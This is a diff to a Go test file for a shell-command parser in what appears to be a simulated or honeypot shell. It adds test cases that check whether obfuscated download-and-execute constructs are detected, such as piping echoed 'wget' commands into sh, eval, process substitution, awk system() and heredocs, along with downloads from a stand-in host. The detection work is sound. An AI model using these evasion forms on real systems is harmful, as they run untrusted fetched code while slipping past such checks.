@@ -264,8 +264,24 @@ func TestFetch_Unclear(t *testing.T) {
 		"which wget || apt-get install -y wget", "dpkg -l | grep wget", "ls -l /usr/bin/curl", "curl --version | head -n 1", "cat wget.log", "ftp",
 		"echo http://192.0.2.10/wget", "rm -f wget", "sh -c 'which wget'", "sudo yum install curl", "ps aux | grep curl", "ls ftp", "echo ftpgets",
 		"ping ftp.example.com", "git clone http://192.0.2.10/a", "ip addr",
+		"ps aux | grep wget | awk '{print $2}' | xargs kill -9", "ps aux | grep curl | awk '{print $2}'", "ps aux | awk '$3 > 50 && /curl/'",
+		"which wget curl; python3 --version", "command -v curl; docker ps", "ls /usr/bin/curl; crontab -l", "[ -x \"$(command -v curl)\" ] && ./x",
+		"grep ftp /etc/vsftpd.conf", "grep ftp vsftpd.conf", "chown ftp /srv/a.txt", "npm install curl", "docker pull curlimages/curl",
+		"redis-cli -u redis://192.0.2.10", "find /usr/bin -name wget | xargs -n 1 ls -l", "(which wget; id); python3 --version",
 	} {
 		assert.False(t, Parse(command).Downloads(), command)
+	}
+	// The name is in a program that only shows it, but goes on from there.
+	const text = "echo 'wget -b " + file + "'"
+	for _, command := range []string{
+		text + " | sh", text + " | cat | bash", text + " | grep wget | sh", text + " | xargs -I{} sh -c '{}'", text + " | xargs", text + " | sudo sh",
+		"(" + text + ") | sh", "( " + text + "; id ) | tee a; sh a", "for i in 1; do " + text + "; done | sh", text + " | (sh)", text + " | { sh; }",
+		text + " | if true; then sh; fi", text + " | while read l; do $l; done", "$(" + text + ")", "eval \"$(" + text + ")\"", "sh <(" + text + ")",
+		text + " > >(sh)", text + " > a; sh a", "grep wget b > a; sh a", "sh -c \"$(" + text + ")\"", "read x <<< 'wget -b x'; $x", "export A=wget; $A -b x",
+		"echo wget | awk '{system($1)}'", "echo wget | awk '{print | \"sh\"}'", "echo 'wget x' | awk '{print > \"a\"}'; sh a", "ls curl | xargs -n1 env", "echo '-exec wget x' | xargs find",
+		"awk -f wget b; sh c", "echo w''get; cat <<E | sh\nwget -b x\nE", "docker run curlimages/curl " + file, "docker exec a wget x", "npx curl x",
+	} {
+		assert.True(t, Parse(command).Downloads(), command)
 	}
 }
 
@@ -291,6 +307,10 @@ func TestPlay_HereText(t *testing.T) {
 	assertSteps(t, s, []fileStep{{"cat > /tmp/d.sh <<EOF\nwget -b " + file + "\nEOF", ""}, {"chmod +x /tmp/d.sh", ""}})
 	for command, want := range map[string]bool{
 		"/tmp/d.sh": true, "sh /tmp/d.sh": true, "nohup /tmp/d.sh &": true, "cd /tmp; ./d.sh": true, "cat /tmp/d.sh": false, "ls /tmp/d.sh": false,
+		"cat /tmp/d.sh | sh": true, "sh < /tmp/d.sh": true, "cd /tmp; sh < d.sh": true, "bash -c \"$(cat /tmp/d.sh)\"": true,
+		"ls /tmp/d.sh | xargs sh": true, "while read l; do $l; done < /tmp/d.sh": true, "cp /tmp/d.sh /tmp/e; sh /tmp/e": true,
+		"$(cat /tmp/d.sh)": true, "(sh) < /tmp/d.sh": true, "sh -c \"$(< /tmp/d.sh)\"": true, "echo \"$(cat /tmp/d.sh)\"": false,
+		"cat /tmp/d.sh | head -n 1": false, "ls /tmp/d.sh; docker ps": false, "rm /tmp/d.sh; docker ps": false,
 	} {
 		assert.Equal(t, want, s.Withholds(Parse(command)), command)
 	}
@@ -345,6 +365,8 @@ func TestSession_Attempt(t *testing.T) {
 		assert.Contains(t, entry.Message, "a shell command could not be worked out: ")
 		assert.NotContains(t, entry.Message, "typed")
 	}
+	assert.Regexp(t, `: string in shell\.TestSession_Attempt\.func\d+:\d+$`, hook.AllEntries()[0].Message)
+	assert.Regexp(t, ` in shell\.\(\*segment\)\.\w+:\d+$`, hook.AllEntries()[1].Message)
 }
 
 // All that one command costs is counted, whoever tries to answer it.
@@ -391,19 +413,38 @@ func TestPlay_Budget(t *testing.T) {
 
 // Nobody waits for the scripts of others.
 func TestPlay_Limit(t *testing.T) {
-	for range maxPlayers {
-		players <- struct{}{}
-	}
 	files, _ := testFiles()
-	s := fileSession(files, "root")
+	s, other := fileSession(files, "root"), fileSession(files, "admin")
+	s.PlayFor("192.0.2.1")
+	other.PlayFor("192.0.2.2")
+	for range maxPlayersPerSource {
+		require.True(t, players.take("192.0.2.1"))
+	}
 	assertUnknown(t, s, "A=1; echo $A", "wget -q http://192.0.2.10/a")
 	assert.True(t, s.Withholds(Parse("wget -q http://192.0.2.10/a")))
 	assertSteps(t, s, []fileStep{{"whoami", "root"}})
-	for range maxPlayers {
-		<-players
+	assertSteps(t, other, []fileStep{{"A=1; echo $A", "1"}})
+
+	// All places together have a limit too.
+	for i := range maxPlayers - maxPlayersPerSource {
+		require.True(t, players.take(fmt.Sprint(i)))
+	}
+	assertUnknown(t, other, "A=1; echo $A")
+	for i := range maxPlayers - maxPlayersPerSource {
+		players.free(fmt.Sprint(i))
+	}
+	for range maxPlayersPerSource {
+		players.free("192.0.2.1")
 	}
 	assertSteps(t, s, []fileStep{{"A=1; echo $A", "1"}})
-	assert.Empty(t, players)
+
+	// A mistake gives the place back.
+	broken := fileSession(files, "root")
+	broken.PlayFor("192.0.2.3")
+	broken.host = nil
+	assert.Panics(t, func() { broken.play(Parse("true; cat /proc/mounts"), testTime, false) })
+	assert.Zero(t, players.used)
+	assert.Empty(t, players.bySource)
 }
 
 // The times that several downloads print add up to the real delay.
@@ -553,8 +594,9 @@ func TestProse(t *testing.T) {
 		"iptables -F; ls":   shelltest.Prose,
 		"./x":               "I will not start this program.",
 		"sudo ls":           "This command lists the files of the current directory.",
-		"kubectl get pods":  "The cluster has no such thing. It was removed a while ago.",
-		"crontab -l; ./a b": "The list has one entry for this user.\n\nThe entry starts a program every hour.",
+		"kubectl get pods":  "I cannot reach a cluster from here. It was removed a while ago.",
+		"docker ps":         shelltest.Prose,
+		"crontab -l; ./a b": "That command shows the entries of this user.\n\nThe only entry starts a program every hour.",
 	} {
 		assert.True(t, Parse(command).Prose(output), command)
 	}
@@ -562,6 +604,10 @@ func TestProse(t *testing.T) {
 		"cat notes.txt": "I will be late today.", "ls": "total 4\n-rw-r--r-- 1 root root 12 Jan  1 00:00 I", "df -h": "Filesystem Size Used Avail Use% Mounted on",
 		"ls x": "ls: cannot access 'x': No such file or directory", "unknown": "bash: unknown: command not found",
 		"./x": "The backup of the disk is now complete.", "sudo ls": "Sorry, user admin may not run sudo on web01.", "ps": "",
+		"docker ps": "Cannot connect to the Docker daemon at unix:///var/run/docker.sock. Is the docker daemon running?",
+		"help":      "These shell commands are defined internally. Type help to see this list.",
+		"ls --help": "Usage: ls [OPTION]... [FILE]...\nList information about the files (the current directory by default).\nSort entries alphabetically if no option is given.",
+		"df --help": "Show information about the file system on which each file resides, or all file systems by default.",
 		"kubectl get pods": "No resources found in default namespace.", "ps ax -o pid,stat,comm": "PID S COMMAND\n12 I netns",
 		"ps -eo user,stat,comm": "root I netns", "crontab -l": "# I will edit this later\n0 * * * * /opt/a", "su bob": "This account is currently not available.",
 		"sh -c 'cat notes.txt'": "I will be late today.", "curl http://192.0.2.10/": "I moved this page. You can find it on the other host.",
